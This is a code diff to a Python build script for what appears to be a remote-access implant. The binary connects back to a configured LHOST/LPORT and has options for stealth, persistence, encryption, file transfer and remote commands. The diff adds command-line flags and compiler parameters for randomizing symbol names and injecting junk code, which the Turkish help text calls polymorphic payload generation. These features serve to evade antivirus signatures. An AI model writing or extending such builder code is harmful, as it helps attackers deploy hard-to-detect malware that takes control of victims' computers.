@@ -183,6 +183,27 @@ def parse_arguments():
     )
 
     parser.add_argument(
+        "--randomize-vars",
+        action="store_true",
+        default=False,
+        help="Değişken ve fonksiyon sembol isimlerini rastgele karakterlerle değiştir (V2-2.5.2)"
+    )
+
+    parser.add_argument(
+        "--junk-code",
+        action="store_true",
+        default=False,
+        help="Junk code injection aktif et (Polimorfik payload üretimi - V2-2.5.3)"
+    )
+
+    parser.add_argument(
+        "--junk-count",
+        type=int,
+        default=15,
+        help="Enjekte edilecek junk kod bloğu sayısı (Varsayılan: 15)"
+    )
+
+    parser.add_argument(
         "--no-strip",
         dest="strip",
         action="store_false",
@@ -223,12 +244,18 @@ def build_payload(args) -> bool:
         ext = ".exe" if args.target_os == "windows" else ""
         out_path = CURRENT_DIR / "output" / f"rric00_{args.target_os}{ext}"
 
+    rand_vars = getattr(args, "randomize_vars", False)
+    junk_active = getattr(args, "junk_code", False)
+    junk_cnt = getattr(args, "junk_count", 15)
+
     print(f"[*] Hedef Platform : {args.target_os.upper()}")
     print(f"[*] LHOST           : {args.lhost}")
     print(f"[*] LPORT           : {args.lport}")
     print(f"[*] Sessiz Mod      : {'Aktif (-DSILENT_MODE)' if args.silent else 'Pasif (Loglar açık)'}")
     print(f"[*] Şifreleme       : {'Aktif' if args.crypto else 'Pasif'}")
     print(f"[*] Gizlilik        : {'Aktif' if args.stealth else 'Pasif'}")
+    print(f"[*] Sembol Değişimi : {'Aktif (Randomized)' if rand_vars else 'Pasif'}")
+    print(f"[*] Junk Code       : {'Aktif (' + str(junk_cnt) + ' blok)' if junk_active else 'Pasif'}")
     print(f"[*] Çıktı Konumu    : {out_path}")
 
     # 3. Derleyici Ön İşlemci Bayraklarını (-D) Hazırla
@@ -241,17 +268,20 @@ def build_payload(args) -> bool:
         enable_filetransfer=args.filetransfer,
         enable_persistence=args.persistence,
         enable_commands=args.commands,
-        heartbeat_interval=args.heartbeat,
-        max_reconnect=args.reconnect,
+        heartbeat_interval=getattr(args, "heartbeat", None),
+        max_reconnect=getattr(args, "reconnect", None),
     )
 
-    # 4. Derleme İşlemini Çalıştır
+    # 4. Derleme İşlemini Çalıştır (Single Source of Truth)
     print("\n[*] Kaynak kodlar derleniyor (Single Source of Truth)...")
     success, res_msg = compiler.compile(
         target_os=args.target_os,
         output_binary=str(out_path),
         defines=defines,
-        strip=args.strip
+        strip=args.strip,
+        randomize_vars=rand_vars,
+        junk_code=junk_active,
+        junk_count=junk_cnt,
     )
 
     if success:
@@ -429,6 +459,9 @@ def build_payload_interactive(console: Console, args) -> bool:
             output_binary=str(out_path),
             defines=defines,
             strip=args.strip,
+            randomize_vars=getattr(args, "randomize_vars", False),
+            junk_code=getattr(args, "junk_code", False),
+            junk_count=getattr(args, "junk_count", 15),
         )
         progress.advance(pipeline)
 
